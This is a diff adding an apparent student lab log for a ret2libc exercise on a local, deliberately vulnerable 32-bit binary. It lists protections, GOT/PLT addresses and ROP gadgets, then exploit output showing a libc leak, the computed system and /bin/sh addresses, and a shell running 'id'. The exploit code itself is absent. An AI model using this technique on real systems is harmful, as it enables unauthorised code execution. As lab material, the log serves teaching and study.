@@ -1,0 +1,86 @@
+############################################################
+# 06_ret2libc3  (cwd: /mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/06_ret2libc3)
+############################################################
+
+===== checksec =====
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+Debuginfo:  Yes
+
+===== key symbols (plt/got/main/bss) =====
+arch: 32-bit
+main                     = 0x8048618
+_start                   = 0x80484d0
+-- plt --
+  __gmon_start__       = 0x8048470
+  __isoc99_scanf       = 0x80484c0
+  __libc_start_main    = 0x8048490
+  gets                 = 0x8048440
+  printf               = 0x8048430
+  puts                 = 0x8048460
+  rand                 = 0x80484b0
+  ret2libcGOT.c        = 0x80484cc
+  setvbuf              = 0x80484a0
+  srand                = 0x8048480
+  time                 = 0x8048450
+-- got --
+  __gmon_start__       = 0x804a01c
+  __isoc99_scanf       = 0x804a030
+  __libc_start_main    = 0x804a024
+  gets                 = 0x804a010
+  printf               = 0x804a00c
+  puts                 = 0x804a018
+  rand                 = 0x804a02c
+  setvbuf              = 0x804a028
+  srand                = 0x804a020
+  stdin                = 0x804a040
+  stdout               = 0x804a060
+  time                 = 0x804a014
+bss() = 0x804a040
+
+===== gadgets (pop|ret) =====
+Gadgets information
+============================================================
+0x080486ff : pop ebp ; ret
+0x080486fc : pop ebx ; pop esi ; pop edi ; pop ebp ; ret
+0x0804841d : pop ebx ; ret
+0x080486fe : pop edi ; pop ebp ; ret
+0x080486fd : pop esi ; pop edi ; pop ebp ; ret
+0x08048406 : ret
+0x0804854e : ret 0xeac1
+
+Unique gadgets found: 7
+
+===== exploit run =====
+[*] '/mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/06_ret2libc3/ret2libc3'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] '/lib32/libc.so.6'
+    Arch:       i386-32-little
+    RELRO:      Full RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+[x] Starting local process './ret2libc3'
+[+] Starting local process './ret2libc3': pid 503
+[*] leak __libc_start_main = 0xf7cf4cb0
+[*] libc base = 0xf7cd0000
+[*] system = 0xf7d1f8d0, /bin/sh = 0xf7e8cde8
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 102B
+[x] Receiving all data: 124B
+[+] Receiving all data: Done (124B)
+[*] Stopped process './ret2libc3' (pid 503)
+uid=1000(xue) gid=1000(xue) groups=1000(xue),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+===PWNED_ret2libc3===
+
+
